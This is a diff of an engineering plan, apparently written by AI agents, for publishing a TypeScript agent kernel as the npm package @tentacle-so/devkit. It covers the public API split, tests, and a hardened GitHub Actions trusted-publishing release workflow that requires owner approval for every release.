+     packages/kernel/.publish && npm login && npm publish --access public`
+     (2FA OTP). This publishes `0.1.0` with no provenance.
+   - (b) *Recommended:* publish a placeholder `0.0.0` (README-only package,
+     same manifest name; `bun run devkit:pack --placeholder` builds it) by hand
+     the same way. Then every real version, starting at `0.1.0`, comes from CI
+     with provenance. After `0.1.0`, `npm deprecate @tentacle-so/devkit@0.0.0
+     "placeholder"`.
+2. On npmjs.com, open `@tentacle-so/devkit`, then **Settings → Trusted
+   publishing → GitHub Actions**:
+   - Organization or user: the repo's GitHub owner.
+   - Repository: `tentacle`.
+   - Workflow filename: `devkit-release.yml`.
+   - Environment: `npm`.
+   - Allowed: `npm publish`.
+   Do this **only when the next tag is ready**, because the configuration
+   expires after 2 days without a successful publish.
+3. GitHub, in the repo: **Settings → Environments → New environment `npm`**.
+   Set required reviewers to the owner, and the deployment branches/tags rule
+   to tag pattern `devkit-v*`.
+4. Bump `packages/kernel/publish.json` to `0.1.0` (or the next version) and
+   add `## [0.1.0]` to `packages/kernel/CHANGELOG.md`. Merge, then `git tag
+   devkit-v0.1.0 && git push origin devkit-v0.1.0`. Approve the `npm`
+   environment run in Actions.
+5. After the first green CI publish, on npmjs.com: **Settings → Publishing
+   access → "Require two-factor authentication and disallow tokens"**. Revoke
+   any token created for step 1 (step 1 needs none: `npm login` is an
+   interactive session).
+
+#### Files (dependency order)
+
+**S3a:**
+1. `packages/kernel/src/internal.ts` (`git mv` of `index.ts`).
+2. `src/index.ts` (new façade).
+3. `src/devkit/{model,messages,run,tool,errors}.ts` (new).
+4. `src/run.ts` + `src/inline-images.ts`: their logic moves under
+   `src/devkit/`; `run.ts` is deleted, its internal `RunAgent*` types go.
+5. `src/loop.ts` (the `runTools` throw, the doc line).
+6. `src/executor.ts` (`authorize` required, `authorizeAll`, the `runPrepared`
+   catch).
+7. `src/tool.ts` (`validate` in the `try`).
+8. `src/zod.ts` (the v4 core adapter).
+9. `packages/kernel/package.json` (`./internal` export, zod peer range).
+10. `tsconfig.json` (`paths`).
+11. The 7 tentacle importers: `core/src/{model,tool,truncation,history-validity,image-file,attachments}.ts`
+    and `agent/src/agent.ts` (specifier only).
+12. Kernel tests: `journey.test.ts` (re-pointed at the façade; scenario moved
+    to `test/fixtures/journey.json`), the new `api-report.test.ts`,
+    `devkit-run.test.ts`, `messages.test.ts`, and `loop.test.ts` /
+    `tool.test.ts` / `contract.test.ts` / `web-runtime.test.ts` (imports, new
+    cases).
+13. `packages/kernel/api/devkit.api.d.ts` (generated).
+14. A root `package.json` script, `devkit:api`.
+
+**S3b:**
+1. `packages/kernel/{tsconfig.build.json,publish.json,pack-files.txt,README.md,CHANGELOG.md}`.
+2. `packages/kernel/consumer/{package.json,tsconfig.json,journey.mjs,worker.mjs}`.
+3. `scripts/devkit-build.ts` and `scripts/devkit-pack.ts`.
+4. Root `package.json` scripts `devkit:build` and `devkit:pack`.
+5. `.gitignore` (`packages/kernel/.publish/`).
+6. `.github/workflows/{devkit.yml,devkit-release.yml}`.
+7. `scripts/test/{devkit-manifest,devkit-release-workflow}.test.ts`.
+8. `changelog.d/tentacle-devkit.added.md`.
+
+Biome must cover the new `.mjs` files (it lints JS).
+
+#### Failure modes (and how each converges)
+
+| Failure | Converges by |
+|---|---|
+| A tentacle file still imports an internal name from the façade root | `tsc` error (the name is gone from `.`). Caught at typecheck, not at run time. |
+| The façade leaks a hook/loop type into its `.d.ts` | Api-report hard assertion 2 (no `loop` / `executor` / … file in the closure). |
+| An accidental new public export | Api-report assertion 1 (allowlist) + the snapshot diff. |
+| An ES2024 / Bun-only API used in shipped code | Compile error under `lib: ES2023, types: []`, plus the Node 20 leg at run time. |
+| The `.d.ts` does not typecheck for a consumer (DOM-only types, missing `types` condition, `.ts` specifiers left in `.d.ts`) | Consumer typecheck with `skipLibCheck: false` on `node16` AND `bundler`. |
+| `rewriteRelativeImportExtensions` leaves a `.ts` specifier in emitted JS | Node leg fails to import. The pack check also greps `dist/**/*.js` for `".ts"` / `'.ts'` specifiers. |
+| The tarball ships `src/`, tests, `internal`, or a secret-looking file | `pack-files.txt` is an exact match. |
+| `repository.url` case differs from GitHub → the provenance publish fails | Read from `git remote` and asserted against the committed constant. The release job fails before publishing, never half-published. |
+| Release run from a fork, a branch or a self-hosted runner | Tag-only trigger, GitHub-hosted runner, and the environment with a required reviewer (workflow test). OIDC tokens are issued to this repo's workflow only; npm verifies repo + workflow file (environment enforcement UNVERIFIED — S3 plan revision 1, R6). |
+| A tag whose version ≠ `publish.json`, or no CHANGELOG section | The release job fails before `npm publish`. |
+| Publish succeeds but provenance is missing | The `npm view … dist.attestations` step fails the job, so the owner sees it. The version is out, though: it is fixed by the next version, never by an unpublish (npm forbids reuse). |
+| Trusted publisher not configured yet | `npm publish` fails with auth; nothing is published; no token fallback exists in the workflow. |
+| Consumer `break`s mid-run / never iterates | Eager start + `return()` abort (`devkit-run.test.ts`). |
+| A rejecting tool `run` / throwing `validate` | Error result, the loop goes on (kernel tests, both the alone and the group path). |
+| A throwing `approve` | The run rejects and the call never runs (test). |
+| A `Model` from somewhere else / a second iteration | `DevkitUsageError` (test). |
+| Base64 image string malformed / `crypto.subtle` missing (non-secure browser) | `DevkitUsageError` / `ImageVerifyUnavailableError` before any request (test). |
+| Two runs share a `Tool` object | Tools are stateless descriptors. `InlineImages` is per run (test: two concurrent runs, separate images). |
+| Zod 4 `toJSONSchema` output differs from v3's | Not a regression, because tentacle does not use `./zod`. Pinned by a snapshot of the emitted schema for one schema on zod 3.25 (`zod/v4`) and on zod 4 in the consumer CI. |
+| S3a's kernel edits change tentacle behaviour | Goldens (50) byte-identical, `git diff --diff-filter=MDR main -- packages/{agent,providers,core,daemon,cli}/test` empty, the single-broker tests, and the owner's harness bench before the S3a merge (the plan's behaviour-preservation rule 3; the S3a diff is in `loop.ts` / `executor.ts`). |
+
+#### Tests (red first, on the assertion)
+
+**S3a:**
+- `api-report.test.ts`: RED today. `src/index.ts` exports ~150 names
+  (runLoop, runRound, allowAll, …), so the allowlist assertion fails. It is
+  green after the split.
+- `devkit-run.test.ts`, each case red on today's `run.ts`:
+  1. `await runAgent(…).result` with no iteration resolves (today: times out;
+     the test uses a 2 s cap that THROWS, AGENTS §9).
+  2. `break` after the first `text` → `result.stop === "cancelled"`, the
+     injected `fetch` saw the abort, and no half assistant message.
+  3. A second iteration → `DevkitUsageError`.
+  4. `usage` events + `result.usage` summed.
+  5. `approve` false / `{deny}` / throw.
+  6. A foreign `Model`.
+  7. A run on a `globalThis` with `Promise.withResolvers` deleted still
+     completes (red today: `run.ts:73`).
+- `messages.test.ts`: the mapping table row by row. **The round-trip property
+  is tested on both providers**: run 1, then `runAgent({messages:
+  [...r.messages, next]})`. The request bodies of round 1 of run 2 must equal
+  a continuation of the internal history (a red-first variant drops
+  `reasoning` on the way out and must fail).
+- `loop.test.ts`: a model that calls a tool, with no `runTools` → it throws
+  the named error within one round (today: it loops; the test caps the rounds
+  at 5 with a throwing guard, so it is red on the assertion, not a hang).
+- `executor` cases in `contract.test.ts`:
+  1. A rejecting `run` in a parallel group settles every call as an error
+     result within a timeout (today: hangs).
+  2. A throwing `validate` → an error result (today: the run rejects).
+  3. Grep guard: no `allowAll` export in `kernel/src`.
+- `journey.test.ts`: re-pointed at the façade (`createOpenAICompatible` /
+  `createAnthropic` / `defineTool` / `runAgent` from `../src/index.ts`). The
+  assertions (a)–(d) + cancel are unchanged, and the scenario is read from
+  `fixtures/journey.json`. Mutation: drop the tool result from the mapped
+  history → (b) red.
+- Type-level: deleting `authorize:` from `agent.ts`'s `runRound` call must
+  fail `bun run typecheck` (recorded as a mutation in Execution).
+- Mutations to record:
+  1. The façade's `return()` not aborting → `devkit-run` case 2 red.
+  2. `runPrepared` without the catch → the group case red.
+  3. Exporting `runLoop` from `index.ts` → api-report red.
+
+**S3b:**
+- `devkit-manifest.test.ts`: RED before the builder exists, on the assertion
+  (the import of the builder module is declared first, as a stub returning
+  `{}`). It checks the exports keys, no `dependencies`, `engines.node`,
+  `repository` (url, case and directory), `publishConfig`, `files`, and the
+  name/version from `publish.json`.
+- `devkit-release-workflow.test.ts`: RED before the workflow exists. It checks
+  no `secrets.`, no `*_TOKEN`, `id-token: write`, a tag-only trigger,
+  `environment: npm`, and a GitHub-hosted runner. Mutation: add `env:
+  NODE_AUTH_TOKEN: ${{ secrets.NPM_TOKEN }}` → red.
+- `bun run devkit:pack` locally: the file list and size pass. Recorded in
+  Execution with its output.
+- The consumer CI: green on all five runtimes **on a PR run** (recorded:
+  run URL, date). Red-first proof: the Node 20 leg run on a branch commit that
+  still has `Promise.withResolvers` fails (or, if run after the fix, the
+  `globalThis` test above stands in — recorded either way). The deep-import
+  check passes.
+- Live use (AGENTS §10): S3 publishes nothing, so S3's "live" check is the
+  consumer CI on the real tarball. The core journey on the PUBLISHED package
+  is S4's.
+
+**Gate** for each sub-slice: `bun run check` green, lint 0/0. Acceptance 1
+(existing agent / providers / core / daemon / cli tests unchanged) holds. Only
+the kernel's own tests change.
+
+#### Owner questions (none blocks S3a; Q1 gates only the first publish)
+
+- **Q1. Bootstrap the npm name with a `0.0.0` placeholder, or publish `0.1.0`
+  by hand?** *Recommendation: the placeholder.* Every real version then has
+  provenance, and the hand publish carries no code. In both cases the owner
+  runs that one publish; no token goes into CI.
+- **Q2. Is a GitHub environment `npm` with the owner as required reviewer OK as
+  the per-release approval?** *Recommendation: yes.* It keeps "publishing is
+  an owner-approved step" for every version, not only the first. The other
+  option is npm's stage-only trusted publishing (`npm stage publish` + a 2FA
+  `npm stage approve`). Whether provenance survives staging is **UNVERIFIED**
+  in the docs read, so it is not the recommendation.
+
+#### S3 plan revision 1
+
+*— claude-opus-5-5, 2026-12-27 — answers «## Plan review — S3» (REQUEST-CHANGES)*
+
+Of the 14 findings, 13 are accepted and fixed. Finding 6 is accepted in part
+and rebutted in part, with a quote. I re-checked the source at `860776277`:
+
+- the alone path awaits `executeCall` (`executor.ts:358-362`), and its
+  `finishCall` is reached from `:486` and `:682`;
+- `span` is passed at `agent.ts:2719`;
+- `ReasoningRecord` (`model.ts:65-83`) holds only strings: `source`, `format`,
+  `field`, `text`, `thinking`, `signature` and `data`;
+- the provider ids are `openai:<model>` (`openai.ts:292`) and
+  `anthropic:<model>` (`anthropic.ts:164`);
+- `inline-images.ts:29` throws a plain `Error`;
+- `tool.test.ts:7-10` imports `zod` v3 + `zodToJsonSchema`;
+- the error classes import only model types (`retry.ts:21-22`, `stream-cut.ts`).
+
+The npm docs were re-read on 2026-12-27: *Trusted publishing* (edited
+2026-10-06) and `npm trust` (edited 2026-06-02).
+
+| # | Finding | Resolution |
+|---|---|---|
+| 1 | The public `.d.ts` closure leaks provider, retry and model internals; assertion 2 is a denylist | **R1** below: an ALLOWLIST closure, the error classes in a leaf, structural public types |
+| 2 | The release job runs untrusted code while it holds OIDC; re-packing means the checked bytes are not the published bytes | **R2**: separate `build` and `publish` jobs; the tarball is checked by sha256; `publish` has no install, checkout or scripts |
+| 3 | A push-access attacker chooses the commit or the workflow | **R3**: a tag ruleset (owner step), an ancestor-of-`main` check, and a build summary that the owner reads before approving |
+| 4 | `contents: read` cannot create the GitHub release | **R2**: a `release` job with `contents: write` and no `id-token` |
+| 5 | A floating npm, and actions pinned by tag | **R4**: an exact Node with its bundled npm, nothing installed in the OIDC job, every action pinned by commit SHA (asserted by a test) |
+| 6 | «npm verifies environment» and «Allowed: `npm publish`» are not in the docs | **R6**: environment enforcement accepted as UNVERIFIED. `--allow-publish` is rebutted with a quote. The doc conflicts are recorded |
+| 7 | «alone and group behave the same» is false; `span` ignored | **R7**: the asymmetry is stated, and `span` is named |
+| 8 | The runtime form of the opaque `Reasoning` is undefined, so JSON drops it | **R8**: a plain JSON value, opaque by type only, plus a JSON round-trip test. Images too (a `Uint8Array` does not survive JSON) |
+| 9 | The `crypto.subtle` row has no code | **R9**: `ImageVerifyUnavailableError` from the leaf; the file is listed |
+| 10 | Zod v3 schemas fail through `zod/v4/core`; the v3 adapter has no home | **R10**: v3 is refused loudly; the v3 adapter, its peer and its test case are deleted; the README states the import |
+| 11 | Counts 8 → 7, 15 → 14 | Fixed in place |
+| 12 | The `LoopHooks` line cites the replaced golden | Fixed in place: the gated `agent-task-lane` (`8604b7492`, restored in S2a round 3) |
+| 13 | The `.d.ts` keep `./x.ts` specifiers | **R11**: the minimum TypeScript is pinned and tested |
+| 14 | `devkit.yml` permissions; the attestation check races propagation | **R4** / **R2**: `permissions: contents: read`; a bounded retry |
+
+**R1 — the public type surface is closed by an allowlist (finding 1).**
+
+- **The errors move to a leaf.** New `packages/kernel/src/errors.ts` holds
+  the six classes (`ModelRequestError`, `ModelServerError`,
+  `ModelConnectionError`, `ModelStreamCutError`, `ToolCallLeakError`,
+  `ImageVerifyUnavailableError`). It also holds the two small types they carry
+  (`CutToolCallInfo`, `ConnectionPhase`), and it has no imports. Each old home
+  (`providers/openai.ts`, `providers/retry.ts`, `stream-cut.ts`,
+  `tool-call-leak.ts`, `providers/images.ts`) does `export { … } from
+  "../errors.ts"`. The class stays ONE object, so `instanceof` holds across
+  tentacle and the façade, and every existing import keeps resolving.
+  `contract.test.ts` asserts identity: the class imported from
+  `internal.ts` `===` the one from `index.ts`, for each of the six. If a class
+  turns out to need a non-leaf type, **STOP**: move that type into
+  `errors.ts`, never import it there.
+- **Public types are structural, under `src/devkit/types.ts`.** It defines
+  `ToolCall`, `Usage`, `JsonSchema`, `RetryOptions`, `RetryInfo`, `Tool`,
+  `Model`, `Message`, `ContentPart`, `Reasoning`, `AgentEvent`, `StopReason`,
+  `AgentResult` and `AgentRun`, and it imports nothing. `Tool` was missing in
+  the first draft; it is now `interface Tool { readonly name: string; readonly
+  description: string; readonly parameters: JsonSchema }`, and like `Model` it
+  carries its `KernelTool` in a module-level `WeakMap`. A foreign object →
+  `DevkitUsageError`. `RetryInfo` is `{ attempt, maxAttempts, code, delayMs,
+  providerId }`.
+- **A type test checks both directions.** `devkit/types.test-d.ts`, which
+  `tsc` checks, has `const _a: KernelToolCall = {} as ToolCall` and the
+  reverse, the same for `Usage` and `RetryInfo`, and the `RetryOptions` ⊂
+  `RetryPolicy` direction. A kernel type drift is then a typecheck error,
+  never a silent public change.
+- **`./zod` imports only `src/devkit/*`.** It builds through `defineTool`,
+  never `tool.ts`.
+- **Assertion 2 is an ALLOWLIST.** The emitted `.d.ts` closure of `index.ts`
+  + `zod.ts` must be exactly `{ index, zod, errors, devkit/* }` (the
+  `devkit/*` files whose declarations are referenced). Any other file — a
+  provider, `retry`, `images`, `model`, `tool`, `loop`, `executor` — fails
+  the test and names the file. The snapshot then changes only when the public
+  surface changes. The reviewer's repro shape (a façade that re-exports the
+  errors from their home modules) is the red-first case: it must fail
+  assertion 2 before the leaf exists.
+
+**R2 — the release workflow is three jobs (findings 2, 4, 14).**
+`.github/workflows/devkit-release.yml` triggers on push of tags `devkit-v*`.
+At workflow level it sets `permissions: {}`, and every job declares its own.
+All jobs run on `ubuntu-latest`, and every action is pinned by SHA (R4).
+
+1. **`build`** has `permissions: contents: read`, no `id-token` and no
+   environment. It runs the untrusted part:
+   - checkout at the tag with `fetch-depth: 0`;
+   - the R3 checks;
+   - `bun install --frozen-lockfile`, `bun test packages/kernel`,
+     `bun run devkit:pack`;
+   - the consumer journey on Node 22 against the tarball;
+   - `npm pack` → `tentacle-so-devkit-<v>.tgz` and its `sha256`;
+   - upload of the tarball as an artifact, with the sha256 as a JOB OUTPUT;
+   - the R3 summary.
+2. **`publish`** has `needs: build`, `environment: npm`, and `permissions: {
+   id-token: write }` only. It has **no checkout, no install, no build and no
+   repo code**. Its steps:
+   - `actions/setup-node` at an exact Node version (R4);
+   - `actions/download-artifact`;
+   - `echo "<sha>  <tgz>" | sha256sum -c` against `needs.build.outputs.sha256`;
+   - `npm publish ./<tgz> --access public --ignore-scripts`.
+
+   The bytes published are the bytes `build` checked. Whatever `build` ran
+   cannot reach the OIDC token, because that token exists only in this job,
+   and this job runs only after the owner's approval.
+3. **`release`** has `needs: publish` and `permissions: contents: write`, with
+   no `id-token`. It checks the provenance attestation with a bounded retry:
+   `npm view @tentacle-so/devkit@<v> dist.attestations`, up to 6 tries, 10 s
+   apart, then FAIL, which tells the owner. Then it runs `gh release create
+   devkit-v<v>` with the CHANGELOG section and the API-report diff (from the
+   build artifact). A failure here comes after a GOOD publish: the release can
+   be re-run (`workflow` re-run of this job). It is never a half-published
+   version.
+
+`scripts/test/devkit-release-workflow.test.ts` (in the gate) now asserts:
+- the three jobs;
+- `id-token: write` ONLY in `publish`;
+- `publish` has no `actions/checkout`, no `bun`, and no `run:` other than
+  the sha check and `npm publish … --ignore-scripts`;
+- `environment: npm` on `publish`;
+- `contents: write` only on `release`;
+- no `secrets.` and no `*_TOKEN` anywhere;
+- every `uses:` is `@<40-hex>`;
+- the trigger is the tag only.
+
+Mutations to record:
+- add `actions/checkout` to `publish` → red;
+- move `id-token: write` to workflow level → red.
+
+**R3 — what an attacker with push access can choose (finding 3).**
+
+- **(a) Owner step, added as step 0 of «First publish».** In GitHub
+  Settings → Rules → Rulesets, create a new **tag** ruleset: target
+  `devkit-v*`, restrict creation, update and deletion, with bypass for the
+  repo owner only. In the `npm` environment, set «Deployment branches and
+  tags» to the tag pattern `devkit-v*`.
+- **(b) In `build`:** `git fetch origin main` and `git merge-base
+  --is-ancestor "$GITHUB_SHA" origin/main`, or FAIL. The tagged commit is then
+  on `main`, and so is its `devkit-release.yml`.
+- **(c) In `build`:** write `$GITHUB_STEP_SUMMARY` with:
+  - the tag, the commit SHA and the version;
+  - the tarball sha256 and its file list;
+  - `git diff --stat <prev devkit tag>..HEAD -- packages/kernel
+    .github/workflows/devkit-release.yml`;
+  - the FULL diff of `devkit-release.yml` and of
+    `packages/kernel/api/devkit.api.d.ts` vs the previous tag.
+
+  «First publish» step 4 now says: read the summary of the `build` job, then
+  approve `publish`.
+- **Residual, stated.** (b) and (c) live in the workflow they guard. They
+  catch mistakes and an attacker who cannot create tags. The attacker is
+  stopped by (a), the ruleset: only the owner creates `devkit-v*`. The
+  environment approval is the last human check. npm verifies the workflow
+  FILENAME, not its content (the reviewer's reading; nothing in the docs says
+  otherwise).
+
+**R4 — pinning (findings 5, 14).**
+
+- `publish` installs nothing. `actions/setup-node` gets an EXACT
+  `node-version` (e.g. `24.x.y`; the executor picks it). Its bundled npm must
+  be ≥ 11.5.1: the step asserts `npm --version` and FAILS, never upgrades.
+  Node must be ≥ 22.14.0 (docs).
+- Every `uses:` in `devkit.yml` and `devkit-release.yml` is pinned by commit
+  SHA with a `# vX.Y.Z` comment. The SHAs are resolved at execution with
+  `gh api repos/<action>/git/ref/tags/<tag>` and recorded in Execution. This
+  is new in this repo (the other workflows use `@v4`). It is scoped to the
+  two devkit workflows; the others are not touched in S3.
+- `devkit.yml` sets `permissions: contents: read` at workflow level.
+
+**R6 — what the docs do and do not say (finding 6).**
+
+- **Accepted:** neither page says that npm enforces the `environment` at
+  publish time. *Trusted publishing*: *"Environment name (optional): If using
+  GitHub environments for deployment protection"*. `npm trust`: *"OIDC claims
+  come from the CI/CD provider and include information such as repository
+  name, workflow file, or environment."* So environment enforcement is
+  **UNVERIFIED**. The real gate is GitHub's environment rule (required
+  reviewer + the tag pattern) plus the R3 ruleset. The failure-mode row is
+  amended in place.
+- **Rebutted:** «allow publish» is in the docs. `npm trust`: *"`--allow-publish`:
+  Allows the trusted publisher to run `npm publish` for the package."* and
+  *"At least one of these flags is required when creating a trust
+  configuration."* Also, *"`npm stage publish` is always allowed."* and
+  *"These permissions are independent."* (Trusted publishing). «First
+  publish» step 2 is made exact: on the website, the GitHub Actions form, with
+  the publish permission enabled (the form's label is UNVERIFIED), or the
+  documented CLI equivalent: `npm trust github @tentacle-so/devkit --file
+  devkit-release.yml --repo <owner>/tentacle --env npm --allow-publish`. That
+  needs *"`npm@11.15.0` or above"*, 2FA on the account, and a non-bypass
+  token type.
+- **Doc conflicts recorded:** *"Each package can have up to 10 trusted
+  publishers configured at the same time"* (Trusted publishing) vs *"the
+  registry only supports one configuration per package"* (`npm trust`).
+  Harmless here: we configure one. Versions: trusted publishing needs npm ≥
+  11.5.1 and Node ≥ 22.14.0; the `npm trust` CLI needs npm ≥ 11.15.0.
+
+**R7 — the run-rejection fix is asymmetric, by design (finding 7).** The catch
+goes into the GROUP path only: `runPrepared` (`:667`), which `void …then` at
+`:565` drives. There, an unsettled promise hangs the group and leaks an
+unhandled rejection. The alone path (`:358-362`, `executeCall` awaited,
+`finishCall` at `:486` / `:682`) keeps propagating a rejection, so the turn
+fails loudly, as today and as that code's comment intends. The plan's «a call
+alone and a group behave the same» is withdrawn.
+
+Not unreachable in tentacle: `span` (`agent.ts:2719`, `timeSpan`) runs inside
+`executeCall`, so a rejecting trace span in a GROUP hung before S3. With the
+catch it becomes an error result. That is a behaviour change only on a path
+that used to hang, so it is no regression. It is pinned by a kernel test
+(a group whose `span` rejects → every call settles, within a throwing
+timeout). The goldens do not reach it (no span throws there), so they stay
+byte-identical.
+
+**R8 — `result.messages` is JSON-safe (finding 8, extended).**
+
+- **`Reasoning`** at run time is the provider's plain `ReasoningRecord`
+  object, unchanged. It holds only strings (`model.ts:65-83`), and its
+  `source` is `openai:<model>` / `anthropic:<model>`, stable across processes.
+  The opaque part is the TYPE only: `declare const reasoningBrand: unique
+  symbol; type Reasoning = { readonly [reasoningBrand]: "devkit.Reasoning" }`,
+  which is a `.d.ts`-only phantom with no runtime symbol. The out-mapping
+  returns the record cast to `Reasoning`. The in-mapping takes it back and
+  checks its shape: a malformed value → `DevkitUsageError`. It is never
+  silently dropped.
+- **The same bug, for images:** a `Uint8Array` in `JSON.stringify` becomes
+  `{"0":…}`. So the out-mapping emits image parts with `data` as a **base64
+  string** (`bytesToBase64`, the kernel's `providers/base64.ts`), which the
+  in-mapping already accepts. `ContentPart.data` stays `Uint8Array | string`
+  on the way in.
+- **Test** (`messages.test.ts`), on both providers, with a reasoning round and
+  an image: run 1, then `JSON.parse(JSON.stringify(r.messages))` + next →
+  run 2. Run 2's first request body must equal the in-memory continuation's.
+  Red-first: a symbol-keyed `Reasoning` or a raw `Uint8Array` out → red.
+
+**R9 — the missing-`crypto.subtle` error (finding 9).** `InlineImages`
+(moving to `src/devkit/images.ts`, the S3a Files list amended) throws
+`ImageVerifyUnavailableError` from `errors.ts`, not `new Error`
+(`inline-images.ts:29` today). The test stubs `globalThis.crypto.subtle` as
+`undefined`, then asserts `instanceof ImageVerifyUnavailableError` and that
+the injected `fetch` was never called.
+
+**R10 — Zod (finding 10).**
+
+- `./zod` accepts Zod-4-core schemas only, i.e. schemas with `_zod`: zod 4's
+  `import { z } from "zod"`, or zod ≥ 3.25's `import { z } from "zod/v4"`. A
+  classic v3 schema (no `_zod`) → `DevkitUsageError("@tentacle-so/devkit/zod
+  needs a Zod 4 schema: import { z } from \"zod/v4\" (zod ≥ 3.25) or \"zod\"
+  (zod 4)")`, thrown when the tool is defined, so it is never a silent bad
+  schema. The README says it.
+- The v3 adapter is **deleted**, not moved: nothing in tentacle uses it
+  (grep), and `internal.ts` never exported it. Removed:
+  - `zod-to-json-schema` from the kernel's `peerDependencies`,
+    `peerDependenciesMeta` and `devDependencies` (the root and other packages
+    keep theirs: tentacle's `ToolRegistry` uses it);
+  - from `tool.test.ts`, the `zodToJsonSchema` import (`:9`) and the case
+    comparing with it, replaced by a snapshot of the `zod/v4` schema's emitted
+    JSON Schema;
+  - its `import { z } from "zod"` (`:8`), which becomes `from "zod/v4"`.
+- A new case: a classic v3 schema → `DevkitUsageError` (red today: the
+  current adapter accepts it).
+- Peer: `zod: "^3.25.0 || ^4.0.0"`, optional. The consumer CI runs `./zod` on
+  zod 4 (the UNVERIFIED half of the original plan's item 7 stays a CI proof,
+  with the same STOP rule).
+
+**R11 — the minimum TypeScript for consumers (finding 13).** The emitted
+`.d.ts` keep `./x.ts` specifiers: `rewriteRelativeImportExtensions` rewrites
+JS only (measured by the reviewer; TS 5.7, `node16` + `bundler`,
+`skipLibCheck: false` → rc 0).
+- The consumer CI adds a TypeScript axis: the repo's **5.7.2** and the
+  current latest 5.x. The README states: "types need TypeScript ≥ 5.7".
+- The executor also tries **5.0** once in the consumer typecheck and records
+  the result. If older TS fails on the `.ts` specifiers, 5.7 stays the stated
+  floor. A post-emit rewrite of the `.d.ts` specifiers is explicitly not done
+  in S3 (it would be a second transform to keep correct); it is carried as an
+  additive option if a user needs an older TS.
+
+**Files, amended.**
+- **S3a** adds `src/errors.ts`, `src/devkit/types.ts`,
+  `src/devkit/types.test-d.ts` (included by the root `tsconfig.json`) and
+  `src/devkit/images.ts` (replaces `inline-images.ts`). It edits
+  `providers/{openai,retry,images}.ts`, `stream-cut.ts` and
+  `tool-call-leak.ts` (re-export the classes from `errors.ts`). It edits
+  `kernel/package.json` (zod peers, R10) and `kernel/test/tool.test.ts`
+  (R10).
+- **S3b**'s `devkit-release.yml` takes the shape of R2/R3/R4, and its test
+  asserts it. «First publish» gains step 0 (the R3 ruleset + the environment
+  tag rule); step 2 takes the R6 wording; step 4 adds «read the build summary,
+  then approve».
+
+**Sizes unchanged:** S3a `M · load-bearing`, S3b `M · cross-module`. R1 adds
+a leaf move inside the kernel, with the same tests and the same goldens.
+
 ## Execution — S0
 
 *— claude-sonnet-5-5, 2026-12-26*
@@ -916,7 +1860,9 @@ the planner (shared blind spots).
 - **Public name (owner 2026-12-26): `@tentacle-so/devkit`.** The npm `@tentacle` scope is taken (an active npm user named «tentacle», packages modified 2026-11-08); `@tentacle-so` was free on 2026-12-26. The owner creates the npm account and the `@tentacle-so` org himself before S3.
 - **npm (owner 2026-12-27):** the owner created his npm account and the `tentacle-so` org; the registry confirms the scope exists (no packages yet). Publishing at S3 goes through npm trusted publishing from GitHub Actions (no token), set up with the owner then.
 - **Stability (owner 2026-12-27): `0.x`.** Breaking changes are allowed in minor versions while at `0.x`, always written in the release notes; the stability promise starts at `1.0`. (Decision 3 closed.)
-- **Still open, decided with the owner before the slice that needs it:** the first outside consumer (before S4; the eval's rule); confirm the hook API stays private (`./internal`, decision 4, recommended) at S3.
+- **Decision 4 (owner 2026-12-27, taken as recommended; reversible until the first publish): the hook API stays PRIVATE.** The public surface is only the façade: `runAgent`, `createOpenAICompatible`, `createAnthropic`, `defineTool`, `Message`/`ContentPart`, the events, `StopReason`, the errors. Tentacle uses a private `./internal` subpath that is NOT part of the semver promise; per «Implementation — S3» it is workspace-only and is not in the published package.
+- **Publishing (owner 2026-12-27):** npm trusted publishing from GitHub Actions (OIDC, provenance, no long-lived token in CI). Agents never publish, never `npm login`, never read an npm token: each publish is a separate owner-approved step.
+- **Still open, decided with the owner before the slice that needs it:** the first outside consumer (before S4; the eval's rule); Q1/Q2 of «Implementation — S3» (gate only the first publish).
 
 ## Plan review
 
@@ -1704,3 +2650,584 @@ Flips (n=2): cancel-async-tasks A 2/2, B 0/2 (it flipped the other way on 14/12 
 **Verdict: NEUTRAL** (a 1-pass difference inside the observed noise) → merge.
 
 **Deviation:** after the 27/12 security update and reboot of the home server, the rootless containers' bridge network could no longer reach the host through its internal alias; the bench proxy used the server's LAN address instead, identically for both arms.
+
+## Plan review — S3
+
+*— claude-opus-5-5, 2026-12-27 (fresh context; SAME model as the plan's author, so shared blind spots are possible — a different model should review S3a's code)*
+
+**VERDICT: REQUEST-CHANGES** (findings 1–4 block S3b's design or the S3a surface; 5–10 are plan fixes; 11–14 nits). The kernel half (S3a hardening) is sound.
+
+**Premises (checked at `f935ca64d`):** TRUE — `index.ts:12-34` 23 `export *`; `run.ts:72-130`, `:73` `withResolvers`, `:74`, `:119`, `:122/:124`, `:132-143`, `:34`; `loop.ts:37`, `:64`, `:593`, LoopHooks doc `:117-129`; `executor.ts:149`, `:201`, `:565`, `:626-630`, `runPrepared` `:667`, `answerOutstandingCalls` `:793`; `tool.ts:77/:81/:85`; `openai.ts:145/:167`; `agent.ts:2716` `authorize:`; tsconfig `paths:14-16`; only core/providers/agent depend on the kernel (`workspace:*`); zod 3.25.76 `v4/core/to-json-schema.d.ts:82`, `parse.d.ts:22`; `build.yml:25` `v*`. Count slips: finding 11. npm facts re-read 2026-12-27 (trusted-publishers, edited 2026-10-06; `npm trust`, 2026-06-02): «package must exist», npm ≥ 11.5.1 / Node ≥ 22.14.0, no self-hosted runners, automatic provenance only from a public repo + public package, exact case-sensitive `repository.url`, 2-day expiry, «disallow tokens» — all TRUE. Two are not in the docs: finding 6.
+
+**Tentacle unchanged:** holds. `agent.ts:2401` always passes `runTools`, and `:2716` passes `authorize`. `runTool`, `InlineImages` and `runAgent` have no user outside the kernel (grep). The bench gate before the S3a merge is recorded (Failure modes, last row). **Debt:** all six S3 items are handled (S2a f3/f4, second S2a f5, S2b f2, second S2b f1/f3), and the carried items have reasons.
+
+**Findings**
+
